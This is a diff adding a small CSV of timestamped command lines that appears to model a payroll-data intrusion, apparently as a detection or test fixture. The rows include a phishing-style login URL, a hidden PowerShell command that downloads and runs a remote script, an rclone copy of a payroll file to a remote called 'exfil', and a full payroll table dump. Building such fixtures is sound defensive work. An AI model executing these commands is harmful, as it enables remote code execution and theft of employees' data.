@@ -1,0 +1,5 @@
+run_id,ts,cmdline
+r1,2026-02-12 09:08:00,chrome.exe http://payrollpulse-login.example.com/verify
+r2,2026-02-12 09:17:00,powershell.exe -nop -w hidden -c IEX(New-Object Net.WebClient).DownloadString('http://198.51.100.22/p.ps1')
+r3,2026-02-12 09:24:00,rclone.exe copy \\FILE-SRV-01\share\payroll\Q1_payroll.xlsx remote:exfil --bwlimit 8M
+r4,2026-02-12 09:35:00,psql -h 10.0.40.10 -U payrollpulse -c '\copy (select * from payroll) to /var/backups/payrollpulse/db_dump.sql csv'
